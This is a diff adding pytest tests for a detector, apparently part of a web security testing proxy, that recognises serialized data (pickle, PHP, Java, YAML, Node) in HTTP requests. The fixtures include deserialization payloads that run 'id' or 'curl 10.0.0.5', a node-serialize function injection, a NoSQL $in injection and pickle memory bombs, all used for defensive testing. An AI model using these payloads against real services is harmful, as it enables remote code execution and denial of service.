@@ -10,6 +10,7 @@ import pickle
 import shutil
 import subprocess
 import time
+import tracemalloc
 import types
 from pathlib import Path
 from urllib.parse import quote, quote_plus, unquote_plus
@@ -125,7 +126,21 @@ def test_the_other_formats_are_recognised_with_their_class_names(data, fmt, name
 def test_ordinary_text_is_not_taken_for_serialized_data(text):
     with pytest.raises(SerialError, match="no serialized data"):
         read(text)
-    assert inner(text) == ([], True)
+    assert inner(text)[:2] == ([], True)
+
+
+@pytest.mark.parametrize("text", ["cool product\nI love it\nVery nice 10.0.0.5\n", "cool\nnice\nReally good 10.0.0.5", "(see below)\n(I1\nl.", "Very\nNice\n(tR 10.0.0.5",
+                                  "return !!user.isAdmin", "x = !!a.b && !!window.React;", "a: !config.items", "KGfoo bar, Y2 K. eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.c2ln"])
+def test_plain_text_and_code_are_not_taken_for_a_pickle_or_yaml(text):
+    assert inner(text)[:2] == ([], True) and serialized.unwrap(text.encode())[0] is None
+
+
+@pytest.mark.parametrize("before", [b"", b"N0", b"Vx\n0", b"\x80\0", b"\x80\1", b"I1\n", b"K\1", b"]"])
+def test_a_pickle_is_recognised_whatever_value_it_begins_with(before):
+    call, plain = pickle.dumps(_Touches("curl 10.0.0.5"), 0), pickle.dumps({"url": "10.0.0.5"}, 0)
+    assert isinstance(pickle.loads(before + plain), dict)           # Python reads it so
+    for data in (call, plain, plain + b"tail"):
+        assert "10.0.0.5" in "".join(v for _n, v in inner(_b64(before + data))[0])
 
 
 # -- broken and huge input ------------------------------------------------------------------------------
@@ -166,6 +181,32 @@ def test_huge_input_ends_soon_and_stays_small(make):
     assert time.monotonic() - start < 10
 
 
+def _names(n: int, size: int) -> bytes:
+    big = b"X" + size.to_bytes(4, "little") + b"A" * size
+    return b"\x80\x04" + big + b"q\0" + b"".join(b"h\0\x8c\x04%04x\x930" % i for i in range(n)) + b"N."
+
+
+_BIG = b"X\x40\x0d\3\0" + b"A" * 200_000 + b"q\0"
+_ARGS = b"cos\nsystem\nq\1(" + b"N" * 90_000 + b"tq\0"
+
+
+@pytest.mark.parametrize("data", [
+    _names(11_000, 150_000), b"\x80\x04" + _BIG + b"(h\0h\0h\0h\0h\0tq\1" + b"h\1h\1R0" * 60_000 + b"N.", b"\x80\x04" + _ARGS + b"h\1h\0R0" * 20_000 + b"N.",
+    b"\x80\x04" + _ARGS + b"h\1h\0\x81" * 20_000 + b".", b"\x80\x04" + _BIG + b"}(" + b"".join(b"\x8c\x04%04xh\0" % i for i in range(20_000)) + b"u.",
+    b"\x80\x04](" + b"N" * 50_000 + b"eq\0}(" + b"".join(b"\x8c\x04%04xh\0" % i for i in range(20_000)) + b"u."])
+def test_a_small_pickle_cannot_use_much_memory_or_time(data):
+    """One large value named again and again in two bytes: 31 KB of text took 1.6 GB."""
+    text, start = _b64(gzip.compress(data)), time.process_time()
+    tracemalloc.start()
+    try:
+        read(text)
+        conduct.inspect("POST", "http://app.test:80", ("http://app.test/", [], data))
+        assert tracemalloc.get_traced_memory()[1] < 120_000_000
+    finally:
+        tracemalloc.stop()
+    assert time.process_time() - start < 8
+
+
 def test_a_pickle_that_grows_when_it_is_drawn_is_cut():
     bomb = b"\x80\x04]\x94" + b"".join(b"](" + b"h%c" % n * 10 + b"e\x94" for n in range(20)) + b"."        # 10^20 values
     d = read(_b64(bomb))
@@ -194,6 +235,16 @@ def test_edits_correct_lengths_and_counts_with_multibyte_text():
         'O:9:"Yönetici":5:{s:4:"name";s:13:"şifreli 😀";s:14:"\0Yönetici\0pin";s:1:"7";s:8:"\0*\0admin";b:1;s:4:"list";a:2:{s:1:"k";N;'
         's:4:"yeni";a:2:{i:0;i:1;i:1;O:1:"B":1:{s:5:"\0*\0é";N;}}}s:7:"\0*\0role";s:1:"x";}')
     assert base64.b64decode(d["forms"]["base64"]).decode() == unquote_plus(d["forms"]["url"]) == d["forms"]["raw"]
+
+
+def test_edits_that_nest_ever_deeper_are_refused(api):
+    deep, path, edits = json.loads("[" * 95 + "]" * 95), [], []
+    for _ in range(20):
+        edits.append({"path": path + ["0"], "value": deep})
+        path = path + ["0"] * 95
+    with pytest.raises(SerialError, match="nested too deeply"):
+        read("a:0:{}", edits)
+    assert api.post("/api/serialized/read", json={"input": "a:0:{}", "edits": edits}).status_code == 400
 
 
 def test_references_follow_their_value():
@@ -367,9 +418,105 @@ def test_passwords_in_serialized_data_count_as_guesses(agent, scope):  # noqa: F
     assert [login(n) for n in (1, 2, 3, 1, 4)] == [200, 200, 200, 200, 428]
 
 
+def _look(url="/", headers=(), body=b""):
+    found = conduct.inspect("POST", "http://app.test:80", ("http://app.test" + url, list(headers), body))
+    return found, "".join(conduct.internal([{"found": found, "connect": "http://app.test:80"}]))
+
+
+FORM = [("Content-Type", "application/x-www-form-urlencoded")]
+
+
 def test_what_unpacks_to_too_much_is_not_taken_as_read():
-    v = _b64(gzip.compress(b"a" * 3_000_000))
-    assert conduct.inspect("GET", "http://app.test:80", (f"http://app.test/?d={quote(v)}", [], b"")).unread
+    for data in (b'a:1:{i:0;s:3000000:"' + b"a" * 3_000_000 + b'";}', b"\x80\4" + b"N0" * 200_000, b"X\0\0\x20\0" + b"a" * (1 << 21) + b"0cos\nsystem\n(S'id'\ntR."):
+        assert _look(body=b"d=" + quote(_b64(gzip.compress(data))).encode())[0].unread
+    many = "a:15000:{" + "".join(f"i:{i};N;" for i in range(15_000)) + "}"
+    assert "serialized data too large" in _look(body=_b64(many).encode())[0].unread
+
+
+@pytest.mark.parametrize("data", [json.dumps(["x" * 100] * 4000).encode(), json.dumps(["x" * 100] * 40_000).encode(), b"plain text. " * 90_000])
+def test_large_packed_data_that_is_seen_to_be_something_else_asks_nothing(data):
+    for body in (gzip.compress(data), b"d=" + quote(_b64(gzip.compress(data))).encode()):
+        assert not _look(body=body)[0].unread
+    if len(data) < conduct.MAX_BODY:
+        assert not _look(headers=[("Content-Encoding", "gzip")], body=gzip.compress(data))[0].unread
+
+
+def test_ordinary_large_objects_ask_nothing():
+    def php(n: int) -> bytes:
+        return ("a:%d:{" % n + "".join(f's:5:"k{i:04}";s:5:"abcde";' for i in range(n)) + "}").encode()
+    assert not _look(body=b"d=" + quote(_b64(php(4000))).encode())[0].unread
+    for data in (php(2000), pickle.dumps([str(i) for i in range(6000)]), pickle.dumps(list(range(9000)))):
+        assert not _look(body=data)[0].unread and not _look(body=b"d=" + quote(_b64(data)).encode())[0].unread
+
+
+P4 = pickle.dumps(_Touches("curl 10.0.0.5"), 4)
+LONG = pickle.dumps(_Touches("curl 10.0.0.5 #" + "a" * 4000), 4)
+
+
+def _multipart(data: bytes) -> dict:
+    return {"headers": [("Content-Type", "multipart/form-data; boundary=BB")],
+            "body": b'--BB\r\nContent-Disposition: form-data; name="f"; filename="a"\r\n\r\n' + data + b"\r\n--BB--\r\n"}
+
+
+@pytest.mark.parametrize("data", [P4, pickle.dumps(_Touches("curl 10.0.0.5"), 2), gzip.compress(P4, mtime=0x6B4F572F), JAVA + b"t\0\x0dcurl 10.0.0.5", P4[:-1] + b"0\x8c\2\r\n."],
+                         ids=["p4", "p2", "gzip", "java", "crlf"])
+def test_raw_binary_data_keeps_its_bytes(data):
+    q = quote(data, safe="")
+    for kw in ({"url": f"/?d={q}"}, {"headers": FORM, "body": f"d={q}".encode()}, {"headers": [("Cookie", f"d={q}")]}, {"url": f"/x/{q}"}, _multipart(data)):
+        assert "10.0.0.5" in _look(**kw)[1], kw
+    for inside in (pickle.dumps({"d": data}), b'a:1:{i:0;s:%d:"%s";}' % (len(data), data)):         # raw bytes in a string of another object
+        assert "10.0.0.5" in _look(headers=FORM, body=b"d=" + quote(_b64(inside)).encode())[1]
+
+
+def test_a_password_in_raw_binary_data_counts_and_its_bytes_reach_no_text():
+    pw = quote(pickle.dumps({"password": "hunter2"}, 4), safe="")
+    assert _look(headers=FORM, body=f"d={pw}".encode())[0].guesses and _look(headers=[("Cookie", f"d={pw}")])[0].guesses
+    found, inside = _look(url="/%ff?%fe=http://10.0.0.5%80/", headers=FORM, body=b"u=http://10.0.0.5\xff/&\xfd=1")
+    json.dumps([found.places, inside], ensure_ascii=False).encode()          # (half a surrogate pair would raise)
+
+
+@pytest.mark.parametrize("kw", [
+    {"headers": FORM, "body": b"d=" + quote(base64.encodebytes(LONG)).encode()}, {"body": base64.encodebytes(LONG)},
+    {"headers": [("Content-Type", "application/json")], "body": json.dumps({"d": base64.encodebytes(LONG).decode()}).encode()},
+    {"headers": [("Content-Type", "text/xml")], "body": b"<a><d>\r\n  " + base64.encodebytes(LONG).replace(b"\n", b"\r\n  ") + b"</d></a>"},
+    {"headers": [("Content-Type", "text/xml")], "body": b"<a><d>" + base64.b64encode(LONG) + b"</d></a>"},
+    {"headers": [("Authorization", f"Bearer {_b64(P4)}")]}, {"headers": [("Cookie", f's="{_b64(P4)}"')]}, {"headers": [("Cookie", f"s={_b64(P4)}.c2lnbmF0dXJl")]},
+    {"headers": [("Cookie", "s=" + quote(json.dumps({"d": _b64(P4)})))]}, {"headers": [("Cookie", "s=" + _b64(b'\4\x08I"\x1bcurl http://10.0.0.5') + "--0a1b2c3d")]},
+    {"headers": FORM, "body": b"d=" + quote(_b64(gzip.compress(b"") + gzip.compress(P4))).encode()},
+    {"headers": FORM, "body": b"d=" + quote(_b64('a:1:{s:16:"http://10.0.0.5/";i:1;}')).encode()}],
+    ids=["mime-form", "mime-body", "mime-json", "mime-xml", "long-xml", "bearer", "quoted", "signed", "json-cookie", "rails", "two-gzips", "php-key"])
+def test_base64_in_lines_and_inside_a_longer_text(kw):
+    assert "10.0.0.5" in _look(**kw)[1]
+
+
+def test_base64_in_lines_is_read_in_a_time_that_grows_with_its_size():
+    for text in (base64.encodebytes(b"\1" * 700_000), base64.encodebytes(b"\1" * 700_000) + b"!", b"abcd efgh " * 100_000 + b"!", b"!, " + b"KGa " * 250_000,
+                 b"a" * 12 + b"=" * 900_000 + b"x", b"!, KG" + b"aaaaaaaaa\n" * 90_000 + b"!"):
+        start = time.process_time()
+        inner(text)
+        assert time.process_time() - start < 2
+
+
+def test_a_field_named_host_in_a_header_s_object_is_no_host_header():
+    v = 'O:1:"A":1:{s:4:"host";s:8:"10.0.0.5";}'
+    assert "10.0.0.5" in _look(headers=[("X-Data", _b64(v))])[1] and "10.0.0.5" in _look(headers=[("X-Data", v)])[1]
+
+
+@pytest.mark.parametrize("data", [
+    pickle.dumps({"pin": 1234}), pickle.dumps({"password": ["a", "b"]}), b'{"pin":1234,"x":"_$$ND_FUNC$$_function(){}()"}', b'{"password":{"$in":["a"]},"x":"_$$ND_FUNC$$_function(){}()"}',
+    b'a:1:{s:3:"pin";i:1234;}', b'a:1:{s:8:"password";a:1:{s:3:"$in";a:1:{i:0;s:1:"x";}}}'])
+def test_numbers_and_lists_count_as_guesses_too(data):
+    assert _look(headers=FORM, body=b"d=" + quote(_b64(data)).encode())[0].guesses
+
+
+def test_harmless_yaml_and_node_data_and_code_ask_nothing(agent, scope):  # noqa: F811
+    texts = [*build("yaml", seconds=5)["forms"].values(), *build("node", seconds=1)["forms"].values(), "x = !user.isAdmin\nreturn !!user.isAdmin",
+             "--- !ruby/object:Gem::Installer\ni: x\n", "a: !!com.app.User\n  name: !!com.app.Name [x]\n"]
+    for text in texts:
+        r = agent.post("/api/repeater/send", json={"method": "GET", "url": f"{scope.origin}/", "headers": [["Cookie", f"s={quote(text)}"]]})
+        assert r.status_code == 200, text
+    nested = build("php", class_name="A", fields={"y": build("yaml", proof="command", command="curl 10.0.0.5")["forms"]["base64"]})["forms"]["base64"]
+    assert "10.0.0.5" in _look(headers=FORM, body=b"d=" + quote(nested).encode())[1]
 
 
 def test_a_large_viewstate_asks_nothing():
